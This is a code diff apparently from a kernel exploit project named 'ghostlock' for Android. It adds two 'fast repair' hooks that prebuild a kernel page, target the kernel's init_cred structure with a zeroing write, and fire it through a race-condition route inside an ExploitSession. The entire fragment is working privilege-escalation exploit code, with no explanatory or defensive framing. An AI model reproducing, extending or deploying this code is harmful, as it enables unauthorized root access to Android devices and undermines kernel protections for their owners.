@@ -150,6 +150,8 @@ namespace ghostlock::route::select_stack {
 
 #include "route/route_lifecycle.hpp"
 #include "route/select_stack_route.h"
+#include "route/route_policy.hpp"
+#include "race/threads.hpp"
 #include "route/tcp_zerocopy_route.h"
 #include "support/trial_log.hpp"
 
@@ -1006,6 +1008,66 @@ namespace ghostlock::route {
                 context.status.kernel_disarmed, context.status.step,
                 context.status.error_number);
         return status;
+    }
+
+    /* pass12 (PR#960 fix 2): SelectPolicy W2b repair hooks - same contract as
+     * MulticastPolicy: the compact select waiter also writes target+8, so
+     * init_cred+8 is repaired with a prebuilt payload before the child is
+     * released. Definitions live here because they are Android-only. */
+    bool SelectPolicy::w2_fast_repair_prebuild(
+        session::ExploitSession &exploit_session) noexcept {
+        const memory::WriteRequest repair_request = memory::WriteRequest::make(
+            exploit_session.addresses.data_alias(
+                exploit_session.addresses.init_cred_image_addr()) + 8,
+            memory::WriteMode::Zero, 1);
+        (exploit_session.heap.current.base) =
+                support::prepare_good_kernel_page(repair_request);
+        if (!(exploit_session.heap.current.base) || !support::stash_prebuilt_page()) {
+            pr_warning("W2 fast repair prebuild failed\n");
+            support::discard_prebuilt_page();
+            return false;
+        }
+        pr_info("W2 fast repair payload prebuilt (select)\n");
+        return true;
+    }
+
+    bool SelectPolicy::w2_fast_repair_activate(
+        session::ExploitSession &exploit_session) noexcept {
+        if (!support::activate_prebuilt_page()) {
+            pr_warning("W2 fast repair activation failed\n");
+            return false;
+        }
+        const memory::WriteRequest repair_request = memory::WriteRequest::make(
+            exploit_session.addresses.data_alias(
+                exploit_session.addresses.init_cred_image_addr()) + 8,
+            memory::WriteMode::Zero, 1);
+        /* pass5 invariant kept for the select route: this caller fires the
+         * route directly, bypassing attack_write - classify the repair target
+         * here too (init_cred+8 is an image anchor, so a proof-free verdict
+         * must be image; the active stage proof is left untouched for the
+         * funnels that run after this route). */
+        const attack::WriteTargetVerdict verdict = exploit_session.classify_write(
+            repair_request.target, sizeof(uint64_t), attack::WriteTargetProof{});
+        if (!verdict.allowed) {
+            pr_warning("W2b repair mode=abort va=%016zx class=%s reason=%s\n",
+                       (size_t) repair_request.target, verdict.klass,
+                       verdict.reason);
+            return false;
+        }
+        /* pass5 INSTRUMENT: this write never reaches attack_write, so it
+         * carries its own write-map line. */
+        pr_info("W2b repair va=%016zx len=%zu class=%s\n",
+                (size_t) repair_request.target, sizeof(uint64_t),
+                verdict.klass);
+        pr_info("W2b: firing prebuilt init_cred+8 repair (select)\n");
+        exploit_session.race.fast_repair.store(1);
+        const Status repaired = race::run_main_route_threads(repair_request);
+        exploit_session.race.fast_repair.store(0);
+        if (!repaired) {
+            pr_warning("W2 fast repair route failed\n");
+            return false;
+        }
+        return true;
     }
 } // namespace ghostlock::route
 #endif // __ANDROID__
